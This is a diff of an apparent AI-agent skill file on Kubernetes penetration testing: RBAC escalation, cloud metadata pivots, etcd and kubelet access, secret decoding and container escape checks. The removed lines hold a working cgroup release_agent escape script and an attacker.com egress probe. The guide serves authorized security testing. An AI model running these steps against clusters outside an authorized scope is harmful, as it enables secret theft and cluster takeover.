@@ -5,251 +5,161 @@ description: Kubernetes cluster security testing - RBAC, API exposure, container
 
 # Kubernetes Security Testing
 
-Kubernetes clusters expose a large attack surface through their API server, kubelet, etcd, and workload configurations. Misconfigurations in RBAC, network policies, and container security contexts are common and frequently lead to privilege escalation, lateral movement, and cluster takeover. This skill covers direct cluster access scenarios. For SSRF-mediated Kubernetes access, see the ssrf skill.
+Kubernetes pentest ladder: identity boundary (what does my token/kubeconfig allow) → workload-identity reachability (SA tokens, cloud metadata from pods) → RBAC confusion (subresource verbs, impersonation) → service-specific escalation (kubelet, etcd, ingress controllers). For SSRF-mediated cluster access, see the ssrf skill.
 
 ## Attack Surface
 
-**Scope**
-- Kubernetes API server (typically port 6443 or 443)
-- Kubelet API (port 10250 authenticated, port 10255 deprecated read-only)
-- etcd (port 2379/2380, stores all cluster state including secrets)
-- Cloud provider metadata endpoints reachable from pods
-- Container runtimes (containerd, CRI-O) via socket access
-- Service mesh sidecars and ingress controllers
+- API server (6443/443), kubelet (10250 authenticated; 10255 deprecated read-only), etcd (2379/2380 — all cluster state incl. secrets)
+- Cloud metadata endpoints reachable from pods
+- Container runtime sockets (containerd/CRI-O), service mesh sidecars, ingress controllers
+- Management UIs: Dashboard, Rancher, ArgoCD
 
-**Entry Points**
-- Exposed API server with weak or anonymous authentication
-- Compromised pod with mounted service account token
-- CI/CD runner with cluster credentials (kubeconfig files, IRSA tokens)
-- Exposed management UIs (Kubernetes Dashboard, Rancher, ArgoCD)
-- Node-level access via SSH, cloud instance metadata, or container escape
+## Rung 1 — Identity Boundary
 
-**Authentication Methods**
-- Service account tokens (mounted at `/var/run/secrets/kubernetes.io/serviceaccount/token`)
-- Client certificates (kubeconfig files, often found in CI/CD configs, home dirs, cloud storage)
-- OIDC tokens, webhook tokens, cloud provider IAM-to-K8s mappings (EKS IRSA, GKE Workload Identity)
-- Anonymous access (enabled by default; unauthenticated requests become `system:anonymous` / `system:unauthenticated`, with only explicitly bound RBAC permissions such as public discovery/info roles)
+First question: **who am I and what can this credential do?**
 
-## Key Vulnerabilities
+Entry contexts and their grammars:
+- **Mounted SA token** — `/var/run/secrets/kubernetes.io/serviceaccount/token` from a compromised pod (JWT bound to one SA, namespaced or cluster-scoped).
+- **Kubeconfig client cert** — often found in CI configs, home dirs, cloud storage; cert CN/O = the identity.
+- **OIDC/IRSA/WIF tokens** — EKS IRSA, GKE Workload Identity: cloud IAM mapped into K8s RBAC.
+- **Anonymous** — enabled by default; unauthenticated requests become `system:anonymous`/`system:unauthenticated` with only explicitly bound permissions.
 
-### Ingress-NGINX Admission
-
-Inventory validating-webhook reachability from the pod network and the controller's service-account permissions. IngressNightmare illustrates controller execution without a Kubernetes account ([advisory](https://kubernetes.io/blog/2025/03/24/ingress-nginx-cve-2025-1974/)). Identify the controller implementation/image, then verify affected builds, backports, and maintenance status against current project or vendor notices; distinguish community ingress-nginx from other NGINX controllers and the Ingress API ([project notice](https://kubernetes.io/blog/2026/01/29/ingress-nginx-statement/)).
-
-### RBAC Misconfigurations
-
-- Wildcard verbs or resources in ClusterRole/Role bindings: `verbs: ["*"]`, `resources: ["*"]`
-- `cluster-admin` bound to service accounts that don't need it
-- Pods running with `automountServiceAccountToken: true` (the default) when no API access is needed
-- `system:anonymous` or `system:unauthenticated` group bound to permissive roles
-- Roles that grant `escalate`, `bind`, or `impersonate` verbs
-
-**Test:**
-```
-kubectl auth can-i --list
+```bash
+kubectl auth whoami                      # current identity
+kubectl auth can-i --list                # full permission surface — always first
 kubectl auth can-i create pods --as=system:serviceaccount:default:default
-kubectl get clusterrolebindings -o json | jq '.items[] | select(.subjects[]?.name == "system:anonymous")'
+kubectl get clusterrolebindings,rolebindings -A -o json | \
+  jq '.items[] | select(.subjects[]?.name == "system:anonymous" or .subjects[]?.kind == "Group" and .subjects[]?.name == "system:unauthenticated")'
 ```
 
-### Exposed APIs
+**Decisive negative:** `kubectl auth can-i` says "no" and the token is namespace-bound with no escalation verbs — the pod is a dead end for cluster takeover; pivot to network or cloud rungs instead.
 
-- API server with `--anonymous-auth=true` and permissive RBAC for anonymous users
-- Kubelet read-only port 10255 serving `/pods`, `/spec`, `/stats`
-- etcd without client certificate authentication: `etcdctl get / --prefix --keys-only`
-- Kubernetes Dashboard with skip-login or default token
-- Metrics endpoints (`/metrics`, `/debug/pprof`) leaking internal state
+## Rung 2 — Workload Identity and Cloud Metadata
 
-**Test:**
-```
-curl -sk https://<api-server>:6443/api/v1/namespaces
-curl -s http://<node-ip>:10255/pods
-curl -s http://<node-ip>:10255/metrics
-```
+Second question: **from a compromised pod, what identities can I reach?**
 
-### Container Escapes
+- SA tokens in every pod by default (`automountServiceAccountToken: true`); tokens minted via the TokenRequest API on K8s ≥1.24 (no auto-created Secret objects).
+- Cloud metadata from pods: AWS IMDS (GCP metadata requires `Metadata-Flavor: Google`; Azure requires `Metadata: true`) — see the aws/gcp/azure skills. EKS Pod Identity (`169.254.170.23`) and ECS (`169.254.170.2`) are separate endpoints.
+- ServiceAccount annotations map pods to cloud IAM: `eks.amazonaws.com/role-arn`, `iam.gke.io/gcp-service-account`, `azure.workload.identity/client-id`. Check across namespaces that untrusted workloads cannot bind to a privileged cloud-identity SA.
 
-- `privileged: true` in securityContext grants all Linux capabilities and device access
-- `hostPID: true` enables `/proc` access to host processes, `nsenter` to host namespace
-- `hostNetwork: true` places the pod on the host network stack
-- Mounted Docker/containerd socket (`/var/run/docker.sock`, `/run/containerd/containerd.sock`)
-- `CAP_SYS_ADMIN` + unconfined AppArmor enables mount namespace escapes via cgroup release_agent
-- Writable `hostPath` mounts to `/`, `/etc`, or `/var/run`
+**Decisive negative:** metadata endpoint unreachable from the pod (hop limit 1, network policy, `ECS_AWSVPC_BLOCK_IMDS=true`), and no SA annotation granting cloud roles — cloud pivot closed; note the reachable in-cluster surface instead.
 
-**Test:**
-```
-# Check if running privileged
-cat /proc/1/status | grep -i cap
-# List host processes via hostPID
-ls /proc/*/cmdline 2>/dev/null | head -20
-# Check for mounted sockets
-ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null
-# cgroup v1 release_agent escape (privileged + CAP_SYS_ADMIN)
-mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
-echo 1 > /tmp/cgrp/x/notify_on_release
-host_path=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /etc/mtab)
-echo "$host_path/exploit.sh" > /tmp/cgrp/release_agent
-echo '#!/bin/sh' > /exploit.sh && echo "ps aux > $host_path/out" >> /exploit.sh && chmod +x /exploit.sh
-sh -c 'echo $$ > /tmp/cgrp/x/cgroup.procs'
+## Rung 3 — RBAC Confusion
+
+Third question: **which verbs/subresources and impersonation rights does my identity hold?**
+
+Wildcard grants are obvious; the high-yield grants are subresource verbs:
+
+| Grant | Escalation |
+|---|---|
+| `create` on `serviceaccounts/token` | mint tokens for any SA (1.24+ TokenRequest) |
+| `create` pods (+ `automount`) | pod with any SA's token, incl. privileged/`hostPath` |
+| `update`/`patch` on `pods/ephemeralcontainers` | inject a privileged ephemeral container into a running pod — no pod-create needed |
+| `create`/`update` on `nodes/proxy` | reach kubelet APIs through the API server, bypassing node RBAC |
+| `escalate`/`bind` | grant yourself any role the escalator/binder can reference |
+| `impersonate` (+ headers sub/group) | act as any user/SA |
+| `create`/`update` on `certificatesigningrequests/approval` | approve CSRs for client certs |
+| `update` on namespaces (labels) | manipulate namespace labels used by NetworkPolicy/admission |
+
+```bash
+kubectl get clusterroles,roles -A -o json | jq -r '.items[] | select(.rules[]?.verbs | index("*")) | .metadata.name'
+kubectl get secrets -A -o json | jq -r '.items[] | select(.type=="kubernetes.io/service-account-token") | .metadata.name'
 ```
 
-### Network Policy Gaps
+Label manipulation: RBAC/NetworkPolicy selecting by label can be bypassed if you can set labels on your pod or namespace.
 
-- No NetworkPolicy objects means all pod-to-pod traffic is allowed by default
-- Egress policies missing, allowing pods to reach cloud metadata, external C2, or internal services
-- Policies that select by namespace label but don't account for label-squatting
-- DNS (port 53 UDP/TCP) often exempted from egress rules, enabling DNS tunneling
+**Decisive negative:** `can-i` grants blocked by admission controllers (OPA/Kyverno/Gatekeeper) — the RBAC path exists on paper but is denied at write time; test with a dry-run before reporting.
 
-**Test:**
+## Rung 4 — Service-Specific Escalation
+
+**API server / etcd / Dashboard:**
+```bash
+curl -sk https://<api>:6443/api/v1/namespaces          # 200 anon = permissive anonymous RBAC
+etcdctl --endpoints=<host>:2379 get / --prefix --keys-only   # no client cert = total cluster state
 ```
-kubectl get networkpolicies --all-namespaces
-# From inside a pod, test lateral reach
-curl -s http://<other-pod-ip>:<port>/
-curl -s http://169.254.169.254/latest/meta-data/
-nslookup attacker.com
+Dashboard with skip-login or default token; `/metrics`, `/debug/pprof` leaking internal state.
+
+**Kubelet (10250)** — accepts commands independently of the API server: anonymous `/runningpods/` or exec on any pod on the node. 10255 read-only still serves `/pods` in legacy clusters. Reachability of 10250 returning 401/403 = auth working, not a finding.
+
+**Ingress-NGINX admission** — inventory validating-webhook reachability from the pod network and the controller's SA permissions. IngressNightmare (CVE-2025-1974) showed controller execution without a K8s account ([advisory](https://kubernetes.io/blog/2025/03/24/ingress-nginx-cve-2025-1974/)). Distinguish community ingress-nginx from other NGINX controllers and the Ingress API; check maintenance status and backports ([project notice](https://kubernetes.io/blog/2026/01/29/ingress-nginx-statement/)).
+
+**Container escape** (needs in-pod execution):
+```bash
+cat /proc/1/status | grep -i cap        # capabilities; privileged: true or CAP_SYS_ADMIN
+ls -la /var/run/docker.sock /run/containerd/containerd.sock   # mounted sockets = host takeover
+ls /proc/*/cmdline                      # hostPID: true exposes host processes
+```
+`hostPID`, `hostNetwork`, privileged pods, writable `hostPath` to `/` or `/var/run`, and cgroup v1 `release_agent` (CAP_SYS_ADMIN + permissive AppArmor/seccomp) are the main escape primitives. Demonstrate host FS read or process visibility without destructive actions.
+
+**Network policy gaps** — no NetworkPolicy = allow-all pod-to-pod; egress usually permits DNS (53), enabling tunneling; metadata reachability per Rung 2.
+```bash
+kubectl get networkpolicies -A
+curl -s http://<other-pod>:<port>/      # lateral reach
 ```
 
-### Secret Management Issues
-
-- Secrets stored as base64 in etcd (not encrypted at rest by default)
-- Secrets injected via environment variables (visible in `/proc/*/environ`, `docker inspect`, crash dumps)
-- ConfigMaps containing credentials, API keys, connection strings
-- Service account tokens auto-mounted into pods that never call the API
-- Helm release secrets containing full chart values with credentials
-
-**Test:**
-```
-kubectl get secrets --all-namespaces -o json | jq '.items[].metadata.name'
+**Secrets** — base64 in etcd (check encryption-at-rest config); env-var injection visible in `/proc/*/environ`; Helm release secrets (`sh.helm.release.v1.*` in kube-system) hold full chart values with credentials; ConfigMaps with connection strings.
+```bash
+kubectl get secrets -A -o json | jq '.items[].metadata.name'
 kubectl get secret <name> -o json | jq '.data | map_values(@base64d)'
-env | grep -iE 'password|key|token|secret|credential'
-cat /var/run/secrets/kubernetes.io/serviceaccount/token
 ```
 
-### Workload Misconfigurations
+**Supply chain** — mutable `:latest` tags without digest pinning; unsigned images without admission policy; ESO/GitOps boundaries: namespace-scoped roles creating `ExternalSecret` resources referencing cluster-wide `SecretStore`s pull arbitrary cloud secrets into a local namespace.
 
-- Containers running as root (`runAsUser: 0` or no securityContext set)
-- Missing `readOnlyRootFilesystem: true`
-- No resource limits (enables resource exhaustion attacks, noisy neighbor DoS)
-- `allowPrivilegeEscalation: true` (the default)
-- Missing `seccompProfile` or AppArmor annotations
-
-**Test:**
-```
-kubectl get pods -o json | jq '.items[].spec.containers[].securityContext'
-kubectl get pods -o json | jq '.items[] | select(.spec.containers[].securityContext.privileged == true) | .metadata.name'
-```
-
-### Supply Chain Risks
-
-- Images pulled from public registries without digest pinning (`:latest` tag is mutable)
-- No image signing or admission policy (Kyverno, OPA Gatekeeper, Sigstore)
-- Init containers or sidecar injectors pulling untrusted images
-- Helm charts from unverified repos with post-install hooks
-- CI/CD pipelines with broad cluster access and no image scanning
-
-**Test:**
-```
-kubectl get pods -o json | jq '.items[].spec.containers[].image' | grep -v '@sha256'
-kubectl get pods -o json | jq '.items[].spec.containers[].image' | grep ':latest'
-```
-
-## Bypass Techniques
-
-**Token Reuse**
-- Service account tokens from one pod can access any API object the SA has permissions for
-- Tokens from CI/CD systems often have broad access (deploy, create, delete)
-- Expired tokens may still work if token verification is misconfigured
-
-**Label Manipulation**
-- If RBAC or NetworkPolicy selects by label, and attacker can set labels on their pod, they can bypass restrictions
-- Namespace labels used for admission control can be manipulated if attacker has `update` on namespaces
-
-**Admission Webhook Bypass**
-- Dry-run requests bypass mutating webhooks
-- Some webhooks only check specific API groups, leaving others unprotected
-- Webhook failures configured as `failurePolicy: Ignore` silently bypass validation
-
-**Kubelet Direct Access**
-- The kubelet API on port 10250 accepts commands independently from the API server
-- If you can reach a node's kubelet, you can exec into any pod on that node
-- Anonymous kubelet access: `curl -sk https://<node>:10250/runningpods/`
+**Admission bypass** — dry-run requests skip mutating webhooks; `failurePolicy: Ignore` silently skips validation when the webhook is down.
 
 ## Testing Methodology
 
-1. **Enumerate access** - Determine current auth context: `kubectl auth whoami`, `kubectl auth can-i --list`
-2. **Map the cluster** - List namespaces, pods, services, nodes, and their labels: `kubectl get all -A`
-3. **Check RBAC** - Review ClusterRoleBindings and RoleBindings for overly permissive grants
-4. **Probe APIs** - Test API server, kubelet, etcd, and dashboard reachability from your context
-5. **Inspect workloads** - Check securityContext, hostPID/hostNetwork, volume mounts, and image tags
-6. **Test network reach** - From compromised pod, probe other pods, services, metadata endpoints, and external hosts
-7. **Extract secrets** - Enumerate secrets, env vars, mounted tokens, and Helm release values
-8. **Escalate** - Chain findings: SA token + permissive RBAC -> create privileged pod -> node access -> cluster-admin
-9. **Benchmark** - Run `kube-bench` for CIS compliance, `kubesec` for workload hardening scores, `trivy` for image CVEs
+1. **Rung 1** — `kubectl auth whoami` + `can-i --list`; classify token vs kubeconfig vs anonymous.
+2. **Map the cluster** — namespaces, pods, services, nodes, labels.
+3. **Rung 3** — subresource-verb sweep; anonymous bindings; impersonation test (`--as=`).
+4. **Rung 2** — from any pod: SA token, annotations, cloud metadata.
+5. **Probe APIs** — API server, kubelet 10250/10255, etcd, dashboard reachability.
+6. **Inspect workloads** — securityContext, hostPID/hostNetwork, mounts, image tags.
+7. **Extract secrets** — secrets, env, Helm values.
+8. **Chain** — SA token + RBAC verb → privileged pod → node/cloud → cluster-admin.
+9. **Benchmark** — `kube-bench` (CIS), `kubesec`, `trivy` for image CVEs.
 
 ## Validation
 
-1. Prove access to resources beyond intended scope (cross-namespace secret read, exec into another team's pod)
-2. Demonstrate privilege escalation path from initial access to elevated permissions (SA token -> cluster-admin)
-3. Show actual credential extraction (token, kubeconfig) and verify it grants claimed access level
-4. For container escapes, demonstrate host filesystem read or host process visibility without destructive actions
-5. Confirm NetworkPolicy gaps by showing successful cross-namespace or metadata endpoint connections
+1. Cross-scope access proven (cross-namespace secret read, exec into another team's pod).
+2. Escalation path from initial access to elevated identity, with each API call and result.
+3. Extracted credential verified against its claimed access level.
+4. Escape demonstrated non-destructively (host FS read / process visibility).
+5. NetworkPolicy gap shown by successful cross-namespace or metadata connection.
 
 ## False Positives
 
-- `kubectl auth can-i` returning `yes` for service accounts that are restricted by admission controllers or OPA policies
-- Kubelet port 10250 reachable but returning 401/403 (authentication is working correctly)
-- NetworkPolicy absent in a namespace that uses a CNI with default-deny (Calico GlobalNetworkPolicy)
-- Service account tokens mounted but unused, with admission controllers preventing their abuse
-- Images using `:latest` tag but pulled from a private registry with immutable tags enabled
+- `can-i` grants blocked by admission controllers or OPA policies.
+- Kubelet 10250 reachable but returning 401/403.
+- NetworkPolicy absent where the CNI enforces default-deny (Calico GlobalNetworkPolicy).
+- SA tokens mounted but admission prevents their abuse; tokens for SAs with no permissions.
+- `:latest` images from a private registry with immutable tags.
+- Webhook `failurePolicy: Ignore` claimed as bypassable while the webhook is always up — needs a down-webhook window to be real.
 
 ## Impact
 
-- Full cluster compromise from a single misconfigured RBAC binding or service account
-- Lateral movement across namespaces and workloads via pod-to-pod communication
-- Cloud account compromise via metadata endpoint access from pods (AWS keys, GCP tokens, Azure MSI)
-- Supply chain attacks via compromised base images or Helm chart hooks
-- Data exfiltration from secrets, ConfigMaps, and persistent volumes
-- Denial of service through resource exhaustion in clusters without resource quotas
+- Cluster takeover from one RBAC binding or SA token.
+- Cloud account compromise via pod→metadata (AWS keys, GCP tokens, Azure MSI).
+- Lateral movement across namespaces; secret/PII exfiltration from etcd, ConfigMaps, volumes.
+- Detection evasion via alert suppression or silent alertmanager/webhook abuse.
 
 ## Pro Tips
 
-1. Start with `kubectl auth can-i --list` to understand your blast radius before probing anything
-2. Service account tokens in `/var/run/secrets/` are your first pivot point from any compromised pod
-3. Test metadata endpoint access early - cloud credentials from pods are the fastest path to cluster-admin
-4. Check for `kube-system` namespace access - controllers there often have cluster-admin equivalent permissions
-5. `kube-bench` output is noisy but highlights the CIS benchmark failures that matter most
-6. Container escapes via cgroup release_agent require `CAP_SYS_ADMIN` (via `privileged: true` or an explicit capability grant) plus permissive AppArmor/seccomp confinement
-7. Helm release secrets (`sh.helm.release.v1.*`) in `kube-system` often contain credentials from chart values
-8. DNS from inside a pod reveals service names: `dig +short SRV *.*.svc.cluster.local`
-9. When testing RBAC, try `--as=` impersonation to check what other service accounts can do
-
-## Modern K8s 1.24+ RBAC, Workload Identity & Secret Store Assessment (2026)
-
-- **Subresource RBAC Verbs (`serviceaccounts/token`, `pods/ephemeralcontainers`, `nodes/proxy`)**:
-  On Kubernetes 1.24+, ServiceAccount tokens are minted via the `TokenRequest` API rather than auto-created `Secret` objects. Audit Roles and ClusterRoles for `create` on `serviceaccounts/token`, `update`/`patch` on `pods/ephemeralcontainers`, `nodes/proxy`, and `certificatesigningrequests` approval rights.
-- **External Secrets Operator (ESO) & GitOps Boundaries**:
-  In clusters using External Secrets Operator (`SecretStore` / `ClusterSecretStore`) or ArgoCD/Flux, verify whether namespace-scoped roles allow creating `ExternalSecret` resources that reference cluster-wide secret stores to pull unauthorized cloud secrets into a local namespace.
-- **Cloud Workload Identity Annotations**:
-  Inspect ServiceAccount annotations across namespaces (`eks.amazonaws.com/role-arn`, `iam.gke.io/gcp-service-account`, `azure.workload.identity/client-id`) to verify that pods bound to cloud IAM roles are isolated from untrusted workloads.
+1. `kubectl auth can-i --list` defines your blast radius — run it before probing anything.
+2. Mounted SA tokens are the first pivot from any compromised pod.
+3. Test metadata reachability early — cloud credentials beat K8s escalation for speed.
+4. `kube-system` controllers often hold cluster-admin-equivalent roles; check access there first.
+5. DNS reveals service topology: `dig +short SRV *.*.svc.cluster.local`.
+6. Helm release secrets in `kube-system` are a frequently-missed credential store.
+7. Test impersonation (`--as=`) to enumerate what other SAs can do once you hold `impersonate`.
 
 ## Tooling
 
-- **kubectl**: `kubectl auth can-i --list` for RBAC surface mapping.
-- **trivy / kube-bench**: Configuration, manifest, and CIS benchmark auditing.
-
-## Modern K8s 1.24+ RBAC, Workload Identity & Secret Store Assessment (2026)
-
-- **Subresource RBAC Verbs (`serviceaccounts/token`, `pods/ephemeralcontainers`, `nodes/proxy`)**:
-  On Kubernetes 1.24+, ServiceAccount tokens are minted via the `TokenRequest` API rather than auto-created `Secret` objects. Audit Roles and ClusterRoles for `create` on `serviceaccounts/token`, `update`/`patch` on `pods/ephemeralcontainers`, `nodes/proxy`, and `certificatesigningrequests` approval rights.
-- **External Secrets Operator (ESO) & GitOps Boundaries**:
-  In clusters using External Secrets Operator (`SecretStore` / `ClusterSecretStore`) or ArgoCD/Flux, verify whether namespace-scoped roles allow creating `ExternalSecret` resources that reference cluster-wide secret stores to pull unauthorized cloud secrets into a local namespace.
-- **Cloud Workload Identity Annotations**:
-  Inspect ServiceAccount annotations across namespaces (`eks.amazonaws.com/role-arn`, `iam.gke.io/gcp-service-account`, `azure.workload.identity/client-id`) to verify that pods bound to cloud IAM roles are isolated from untrusted workloads.
-
-## Tooling
-
-- **kubectl**: `kubectl auth can-i --list` for RBAC surface mapping.
-- **trivy / kube-bench**: Configuration, manifest, and CIS benchmark auditing.
+- **kubectl** — `auth whoami`/`auth can-i --list` for RBAC surface mapping; `--as` impersonation.
+- **trivy / kube-bench** — image CVE scanning and CIS benchmark auditing.
+- **jq** — RBAC/secret filtering as shown above.
+- Sandbox note: `kubectl` may need installation (`sudo apt-get install kubectl` or the official static binary); all cluster interaction works over HTTPS from the sandbox when network reachability exists.
 
 ## Summary
 
-Kubernetes security failures typically chain: a single misconfigured role binding or missing network policy enables lateral movement, which leads to secret extraction, which leads to cloud credential access. Test the chain, not just individual findings. Start from the auth context you have, enumerate what it can reach, and escalate methodically.
+Kubernetes failures chain: a single RBAC binding or missing network policy enables lateral movement → secret extraction → cloud credential access. Start from your auth context, enumerate what it can reach, and escalate methodically — test the chain, not isolated findings.
